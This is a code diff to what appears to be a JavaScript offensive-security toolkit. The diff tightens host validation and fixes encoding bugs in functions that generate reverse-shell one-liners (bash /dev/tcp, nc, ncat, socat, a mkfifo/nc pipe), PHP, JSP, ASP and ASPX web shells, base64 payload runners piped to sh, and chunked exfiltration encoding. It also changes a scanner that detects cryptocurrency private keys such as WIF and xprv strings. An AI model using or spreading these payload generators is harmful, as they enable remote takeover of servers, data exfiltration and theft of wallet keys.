@@ -17,10 +17,11 @@ export function buildReverseShell(type, host, port) {
   const h = String(host || "").trim();
   const p = Number(port);
   if (!h) throw new Error("reverse_shell requires target host");
+  if (!/^(?:[A-Za-z0-9](?:[A-Za-z0-9.-]{0,253}[A-Za-z0-9])?|[0-9A-Fa-f:]+)$/.test(h)) throw new Error("host must be a hostname or IP address without shell characters");
   if (!Number.isInteger(p) || p < 1 || p > 65535) throw new Error("target port must be 1-65535");
   const commands = {
     bash: `bash -i >& /dev/tcp/${h}/${p} 0>&1`,
-    sh: `sh -i >& /dev/tcp/${h}/${p} 0>&1`,
+    sh: `d=$(mktemp -d);mkfifo "$d/f";cat "$d/f"|sh -i 2>&1|nc ${h} ${p} >"$d/f";rm -rf "$d"`,
     nc: `nc ${h} ${p} -e /bin/sh`,
     ncat: `ncat ${h} ${p} -e /bin/bash`,
     socat: `socat TCP:${h}:${p} EXEC:/bin/bash,pty,stderr,setsid,sigint,sane`,
@@ -49,8 +50,9 @@ export function encodePayload(command, encoding = "raw", type = "bash") {
   const cmd = String(command || "");
   if (!cmd) throw new Error("payload is empty");
   if (enc === "raw") return { encoding: "raw", runner: cmd, payload: cmd };
+  if (enc === "url" && String(type).toLowerCase() === "powershell") throw new Error("PowerShell URL encoding is not supported; use raw or base64");
   if (enc === "url") {
-    const encoded = encodeURIComponent(cmd);
+    const encoded = encodeURIComponent(cmd).replace(/'/g, "%27");
     return {
       encoding: "url",
       payload: encoded,
@@ -59,6 +61,7 @@ export function encodePayload(command, encoding = "raw", type = "bash") {
   }
   if (enc === "base64" || enc === "base64url") {
     if (String(type).toLowerCase() === "powershell") {
+      if (enc === "base64url") throw new Error("PowerShell -EncodedCommand requires base64, not base64url");
       return {
         encoding: enc,
         payload: Buffer.from(cmd, "utf16le").toString("base64"),
@@ -66,8 +69,8 @@ export function encodePayload(command, encoding = "raw", type = "bash") {
       };
     }
     const b64 = Buffer.from(cmd, "utf8").toString(enc === "base64url" ? "base64url" : "base64");
-    const decode = enc === "base64url" ? "tr '_-' '/+' | base64 -d" : "base64 -d";
-    return { encoding: enc, payload: b64, runner: `echo ${b64} | ${decode} | sh` };
+    const decode = enc === "base64url" ? `tr '_-' '/+' | awk '{printf "%s%s",$0,substr("====",1,(4-length($0)%4)%4)}' | base64 -d` : "base64 -d";
+    return { encoding: enc, payload: b64, runner: `printf %s '${b64}' | ${decode} | sh` };
   }
   throw new Error(`unsupported encoding: ${encoding} (use ${ENCODINGS.join(", ")})`);
 }
@@ -78,7 +81,7 @@ export function buildWebshell(kind, parameter = "cmd") {
   const shells = {
     php: { ext: ".php", content: `<?php system($_REQUEST["${p}"]); ?>` },
     jsp: { ext: ".jsp", content: `<% Runtime.getRuntime().exec(request.getParameter("${p}")); %>` },
-    asp: { ext: ".asp", content: `<% eval request("${p}") %>` },
+    asp: { ext: ".asp", content: `<% Set sh=CreateObject("WScript.Shell"):Set ex=sh.Exec("cmd.exe /c "&Request("${p}")):Response.Write ex.StdOut.ReadAll() %>` },
     aspx: { ext: ".aspx", content: `<%@ Page Language="C#" %><% System.Diagnostics.Process.Start("cmd.exe", "/c " + Request["${p}"]); %>` },
   };
   const shell = shells[k];
@@ -103,7 +106,7 @@ export function exfilEncode(data, method = "base64", options = {}) {
     decodeHint = "base64 -d";
   } else if (m === "base64url") {
     encoded = raw.toString("base64url");
-    decodeHint = "tr '_-' '/+' | base64 -d";
+    decodeHint = `tr '_-' '/+' | awk '{printf "%s%s",$0,substr("====",1,(4-length($0)%4)%4)}' | base64 -d`;
   } else if (m === "hex") {
     encoded = raw.toString("hex");
     decodeHint = "xxd -r -p";
@@ -120,7 +123,9 @@ export function exfilEncode(data, method = "base64", options = {}) {
   } else {
     throw new Error(`unsupported exfil method: ${method} (use ${EXFIL_METHODS.join(", ")})`);
   }
-  const size = Math.max(1, Math.min(4096, Number(options.chunkSize) || 76));
+  const requestedSize = options.chunkSize === undefined ? 76 : Number(options.chunkSize);
+  if (!Number.isInteger(requestedSize) || requestedSize < 1 || requestedSize > 4096) throw new Error("chunkSize must be an integer from 1 to 4096");
+  const size = requestedSize;
   const chunks = [];
   for (let i = 0; i < encoded.length; i += size) chunks.push(encoded.slice(i, i + size));
   return {
@@ -209,6 +214,7 @@ function decodeBech32(value) {
   const version = payload[0];
   const program = convertBits(payload.slice(1), 5, 8, false);
   if (!program) return null;
+  if (version > 16) return null;
   if (version === 0 && (encoding !== "bech32" || ![20, 32].includes(program.length))) return null;
   if (version > 0 && (encoding !== "bech32m" || program.length < 2 || program.length > 40)) return null;
   return { hrp, version, encoding, program };
@@ -238,10 +244,10 @@ export function scanWallets(text) {
     if (!ok) continue;
     pushUnique(wallets, { kind: decoded[0] === 0x00 ? "btc-p2pkh" : "btc-p2sh", value, valid: true, check: "ok (base58check)" });
   }
-  for (const m of s.matchAll(/\b[5K][1-9A-HJ-NP-Za-km-z]{50,51}\b/g)) {
+  for (const m of s.matchAll(/\b[5KL][1-9A-HJ-NP-Za-km-z]{50,51}\b/g)) {
     const value = m[0];
     const decoded = base58Decode(value);
-    const ok = base58CheckValid(decoded) && (decoded.length === 37 || (decoded.length === 38 && decoded[37] === 0x01)) && decoded[0] === 0x80;
+    const ok = base58CheckValid(decoded) && (decoded.length === 37 || (decoded.length === 38 && decoded[33] === 0x01)) && decoded[0] === 0x80;
     if (ok) pushUnique(wallets, { kind: "wif", value, valid: true, check: decoded.length === 38 ? "ok (base58check, compressed)" : "ok (base58check, uncompressed)" });
   }
   for (const m of s.matchAll(/\b(?:xprv|xpub|ypub|zpub)[1-9A-HJ-NP-Za-km-z]{100,120}\b/g)) {
